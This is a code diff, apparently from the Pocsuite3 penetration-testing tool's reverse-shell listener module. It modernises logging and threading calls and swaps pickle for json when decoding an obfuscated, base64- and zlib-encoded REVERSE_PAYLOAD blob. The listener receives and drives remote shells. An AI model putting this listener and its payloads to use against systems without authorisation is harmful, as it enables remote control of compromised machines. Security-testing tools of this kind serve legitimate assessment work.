@@ -1,5 +1,5 @@
 import base64
-import pickle
+import json
 import zlib
 import select
 import socket
@@ -45,7 +45,7 @@ def get_sock_listener(listen_port, listen_host="0.0.0.0", ipv6=False, protocol=N
     except socket.error:
         s.close()
         if conf.connect_back_host in kb.data.local_ips:
-            logger.warn(f'unable to listen on {listen_host}:{listen_port}, check if the port is occupied.')
+            logger.warning(f'unable to listen on {listen_host}:{listen_port}, check if the port is occupied.')
         return None
 
     if protocol == socket.SOCK_STREAM:
@@ -65,7 +65,7 @@ def get_tcp_listener(listen_port=DEFAULT_LISTENER_PORT, listen_host="0.0.0.0", i
 
 def start_listener():
     t = threading.Thread(target=exception_handled_function, name="listener-thread", args=[listener_worker])
-    t.setDaemon(True)
+    t.daemon = True
     t.start()
 
 
@@ -153,7 +153,7 @@ def send_shell_commands_for_console(client):
             data_to_stdout(resp)
 
         except KeyboardInterrupt:
-            logger.warn('Interrupt: use the \'quit\' command to quit')
+            logger.warning('Interrupt: use the \'quit\' command to quit')
             continue
 
         except Exception as ex:
@@ -188,7 +188,7 @@ def send_shell_commands(client):
             data_to_stdout(resp)
 
         except KeyboardInterrupt:
-            logger.warn('Interrupt: use the \'quit\' command to quit')
+            logger.warning('Interrupt: use the \'quit\' command to quit')
             continue
 
         except Exception as ex:
@@ -324,7 +324,7 @@ def handle_listener_connection():
                 data_to_stdout("Command Not Found... type ? for help.\n")
 
         except KeyboardInterrupt:
-            logger.warn('Interrupt: use the \'quit\' command to quit')
+            logger.warning('Interrupt: use the \'quit\' command to quit')
             continue
 
 
@@ -333,42 +333,42 @@ class REVERSE_PAYLOAD:
     # Pocsuite3 is an open source security tool, not virus.
     # I believe that this is a false positive of your antivirus tool :)
     payload = (
-        b'eJyVV19z20QQLzTQTqevPMLcaFRLAll2HFzAijwkrksCxvbYLm0n43Fl+ZSI2JLQ'
-        b'nZuY2DPwrkfxyAsfgC/D8MKX4Cuwe5Icx6R0cGak097e7m/39l9+2vnl4uEd8Vsl'
-        b'avxuu5HEzWhGSnwWllxzdu56bpB/OTbPlsvS2PNL7IwUPVKpF3aXvkOuyitytbsi'
-        b'9ZQlie+2G5Uk/gC2ipTkBzIusbuXxLugq+imUkNQ5weT7IOEpFAgG3LLKT2J3zs8'
-        b'6B+Vk/ijVH+9QEoT+rrEnbAEvCXBC5iSeAcZk1gd28jpEOW/DyiZaAD9eOtI4ZSb'
-        b'BXsWmrecXO+hgPcHzVa7OUjiARoWbVh27chwubxpqMnp1Kf82tL9jC932m49t32n'
-        b'2+y1kvjPkEZTdKsyZ5T0A+ecclP2LAlESKYcWiDGZIKs9vXu09ExgNL7ncY3o/6g'
-        b'1zz4Vj+lPIwCHowXvj2jqgQmSZpmeq7qBL5PHTyHAuzJJBp5viqHugcYRzYP4MPT'
-        b'4Hd1FYTUV/uDJ8dtXaoX+pJm5pTOs8E2qdnr5SR6SR1Vuo4hIK1WJrqv+3Jw1Gkn'
-        b'8V/hgp8FvrgCbxYGESepOTqbjwG4QxnTA2YyKyUbmbHZ10Fmcfa5YbhmMiO3UBXu'
-        b'0sFXYHnAjMk8rKjMcL0p9QNV08uaSW4h795OrmhmaF2jMxx7OlVPcislXQI7hxpa'
-        b'ebd71E3iJ+FZCCFCFBlRWi4+ha+uUf3LUWS/sAfxu4dJtycJYTu9Z4cvk/jHaD5e'
-        b'gLjUYhEa9NLjxHOJG0TnpmMNGt00UAyfXmRKJNACYi7OwAjVmU0sx4DAYJp53DFC'
-        b'AQaIuhRJcNlLL1g6Rhh5PkgNjIjak9WK+hPE8PXBdwdJ/GtELNKb+9ybUZSTLVXt'
-        b'QQgbkSGsyTyCCYY+ceCBdFLdr2/nlig4+4UqWRKBkKBOMoU4NMkkIDKu0BNVcEkV'
-        b'ST6VhsRmpM8B5enJEBQbF7bHnwaRqiXxg27nebPXP2q2WsmLv9+5c0d2ph4FcyzS'
-        b'phfFzvh7iArSXzBOZ0Yb40b4ixnguobgVBWApqR3IzMOeGZwOBNjfEV5X9BUzTwZ'
-        b'Lzg9GQ5lfDNgKhvG42p1r7p8dAUyVpnPIZVQQCrK6IF9anpCJ2WdpEujRf1TfqZp'
-        b'pAj2luEqTHlicxsOqhu4i4NFSNuQzLkFA3oJmdBvHB83fSeYgEe0DCIsczWoxUNj'
-        b'4CbHtnOOQj16SVINWNvB+505L6bHyAZrRSDPz31ClG6fKPBWw4uJZnRtfobEOlGy'
-        b'I6APpZ9wxEUzSMNaTUAU0A4RknqtYO1k43nkcaqu5QDs9Tp3z5r36XTOzlQNfJxf'
-        b'TGMaMIoRcK/Tbbb7faigP2/WZ3ajPrMb9ZlBfd5MwIwouh5mCGNTwkZZIBV/mHuY'
-        b'fVmFwYpeg2CpZ1pu6AQ0UAdGiObFQwjGdTlw+CW3UltGIAjdNXLgCxxwIoE6yaqf'
-        b'SK9p5LmLUUhpBN+uPWVU3ySOsKznO8NhnuMys77MRKeVIkOuouBaqZQBlnSZRn6A'
-        b'T+DW98p6Wj1HjdZxsz0YNTrtdrMx0AVW7ASZ9KnlYv0ANUgU+S5PdTmAywksqOPT'
-        b'YAK95oGUkQwL1qYbzsURQVzBTymI8eDTdHjIu+L1EJH1aRgfDtd9urxf2P1srygq'
-        b'JoHVLdUEOAUTVAt8VsQLqte9tGdj278xjZB/jyPbjTpvy4C2msTd/9PzNyebN/f7'
-        b'u61nUFj/mM5ttF+aBtBVCLMiCoEWUVVJL1HRzHSHWzZjNII+aIDlKrQ1Xsu73Ubp'
-        b'Sqspj+YU62h6NNIvLV6LqEO915ArmUA3FwgVP20Ika5Eipbvj/N9t4bFWVU+thWh'
-        b'FbNTHUMH8yemW3PSBEQ02UpK4vs4y4j4j3+7Mc8cd2q1tPTCu9/CeUb0MGxoOkwo'
-        b'cgjB41hbbMU69rUuxP4BzCxWXVrHMmyOstSYQQBa9XKeDmzBBGzZ0WVP/3z3iwrG'
-        b'LVAv0nrj6K9k7xVGJQ6H2GkhSpztVqu4G811q4UbPBh5aVQy0TvdrX7+aALxCI8K'
-        b'PiXdxT8NtN1Hbal3ft9SGOV155Yu34EtOCQ8Ih4bPf/NE4CWz0RvGQXQGvb2eeB+'
-        b'u3EwSLF/6GMT3/gHoFhE5Pm/AXPjH5hWGLM='
+        b'eNqVVwlv4kYU/isj5MV2awyB0gPHqISyTVoKCLNdrQJijT1O3Bjb9QybIOC/'
+        b'972ZMZBD2zaRfLx55+d3sauM+pUOqRRrUufrvB4564cojrLyLfC5etzXV3Fa'
+        b'Z/ekFpNmt3qxTwOyaxzI7uJAupKlYhFQ10R9cFijpBRRfPK8pezVIqk5B5Np'
+        b'FqoXkpNqlZzpbkg6yl71vOsGSksvulVSD+mXOg/yOnDXBTd4VrIi58pH3oDo'
+        b'XxfRS5nmG0LVO+5U/XXuvCF7PJMqZoPhaDArAyzOIjyBmu/3zwN2OE1Syk8R'
+        b'Xyq+Er6L7gmDyWA6RP05LRKEWN8wSrwseKDc0WJ3XgEt84qj5S6ocpg4MDxr'
+        b'8n55A55Z3rj/+9KbTQe9P6w7yvMi49lqm/praswrENm8YppOHBlBlqY0QElU'
+        b'4YdhsYxTQ8utGDxd+jyDl9iEv90uy2lqeLNfbkbWvNKteqDCKWnjD7PXxMF0'
+        b'eiLSJxqA6VNyIfFwcASck0+z6/FIhLvl91kqPkq8zrOCExmaxTYrCCKgjFkZ'
+        b'c5grybYKXL31VPTq9QwE02F2GauhwLMAOUAhY3a4yZsGs6M4oWlmmFbDdMgb'
+        b'5Iu3yU3Tyd2Tf3bgJ4lxe4wVDM0rGO/CVNFeT0So9zmkDtE19NaN8CqQO/fu'
+        b'NWzkstqC9G5hbbYQQ6Fy+uHqk8jGzWoLSmX8Im3oU8xJHJEoKx6cwJ31JzKJ'
+        b'7JQ+Hk3B/eKAyh7vISgjWIduYEPaMNO5Gdu5cAuIwFcA1263j7N9YOdFnILu'
+        b'zC6oHx4ONA2FL7/1/uwJX4hLppuUx2uKutSjYc7THE4KW4RWwoSlKIEKxA0P'
+        b'Sfuy+7ISRaO6rLbJnghfCdomCWSrQ8KMaPiE0LQBozaSUgrAE58Rj4O7d7cL'
+        b'tG8/+jF/nxWGKb7H+ONg6l0PhqLgtCCJKcTlkhF9rI1Xf0HKEG/LOF3bI0wq'
+        b'AR+zAcm+4DR08E2Xn0tjHBxag7BSY/9KuSdohuncrrac3i4WGt4ZMDVs+/t2'
+        b'u9Xev9uBjoOCHyoOFUhV9hQCNKSERRoWkY/2kKZ3/N40SQ0CbsA3cbTQ5z4I'
+        b'Gmd+12bbnI6g6ssIZvQJysTr39wM0iALARFTuQiPpRm0EmMw8ElXfvCASmP6'
+        b'RKQFHAoA/3jDa1KMnLE2heel3LdEn3hEh7uRP4amPfH5PRK7RFciYA+133L0'
+        b'iyqXFp2OcFG4doUuGScDR5Dtj0XMqXHUA24fn0t4jrzvkw27N0zAuPww/SRj'
+        b'VCbAeDIYed7wZTtnz9o5e9bOGbTz86JURDEwsVwYSwhbqlSq/b2JsRxVA8IB'
+        b'0IF06Sorz2yqBrFU/hybRMCfuCuDWYIexGsZwBsgADUE5uYVtwtPX2gRR9tl'
+        b'TmmBlMhPGLWekZc4BY5ni0VZ9Rpzf1YGZP9Q7htCfadeV25DfWq0SDO8Ar/V'
+        b'aliyxy77w5vBaLbsj0ejQX9mCZ9xcij9iRthTwFDSBTlryWWlsFXylzo9kkW'
+        b'4nSap2hBUG1XvjpRvhGCgn6AP70ql4zv1BJSztTTMlJO+tazSd+4rF780KqJ'
+        b'vkrg6Y0OA5yCCToIXpvidjb1m6/2GvJ6sXk56k+DfdRv/9+94XxL+trOMPwg'
+        b'Gm+y8RGHeSXJYBQR5hYUErCghi6/q2468oS7PmO0gPFpAwAGzELeKYfkWVOT'
+        b'jZYXG4otVooW1pPLOwUNaPwFqkgpjEqFMBTk1CgsvdDN8nxVnkcd7NuG/o2v'
+        b'C6tYt8YKxl0aOlEnkKWJ3qineaXciY6Fcb4X3Yw7HdmX4e4NcSsS8w6HnwVb'
+        b'jpZDNgXuC7ZaF2fgBEqiB3uP2xXTUGU4HC9VzawhLd1uoywTtmXCdy2wtNj6'
+        b'8eKnJmYzUB9lOwqsz1r8GbP0OJmbb41mPTobxq8Gv82zZSyzlIk5G73cAt6F'
+        b'kKBwaeIVpCL8N482S5xemC3K5vTGbjCGI5AS2IjL2abw9b3BLHerf1kgMCr2'
+        b'37aIUb83K2NIceif/cyo1TCC8sfG4R9EFQtR'
     )
-    vars().update(pickle.loads(zlib.decompress(base64.b64decode(payload))))
+    vars().update(json.loads(zlib.decompress(base64.b64decode(payload))))
     del payload
 
 
